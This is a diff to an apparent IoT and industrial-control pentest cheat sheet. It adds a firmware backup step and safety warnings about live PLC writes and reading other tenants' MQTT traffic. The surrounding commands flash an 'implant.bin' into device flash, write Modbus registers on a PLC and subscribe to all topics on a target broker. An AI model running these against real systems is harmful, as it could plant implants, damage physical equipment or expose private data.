@@ -198,6 +198,8 @@ If you have a root shell:
 
 ```bash
 cat /proc/mtd          # list partitions
+# Lab-owned hardware only: dump the partition first, or a bad write bricks the device
+mtd_debug read /dev/mtd2 0 0x10000 mtd2-backup.bin
 mtd_debug erase /dev/mtd2 0 0x10000
 mtd_debug write /dev/mtd2 0 0x10000 implant.bin
 ```
@@ -329,6 +331,8 @@ Targets: garage doors (KeeLoq rolling-code analysis), smart plugs (fixed code = 
 from pymodbus.client import ModbusTcpClient
 c = ModbusTcpClient('10.0.0.5', port=502)
 c.read_holding_registers(0, count=20, slave=1)
+# Writes to a live PLC can cause physical damage. Default to reads; write only on lab
+# or explicitly authorized assets with the operator present.
 c.write_register(40, 1, slave=1)    # No auth in the protocol
 ```
 
@@ -356,6 +360,8 @@ Snap7 library; PLC start/stop, DB read/write commands historically unauthenticat
 ## MQTT / CoAP
 
 ### MQTT Anonymous Subscribe
+
+> On a multi-tenant vendor broker, other customers' messages are not yours to read. Prove cross-tenant access between two accounts and devices you own, stop at the first foreign message, and never publish to a topic for a device you don't own.
 
 ```bash
 mosquitto_sub -h target.broker -t '#' -v
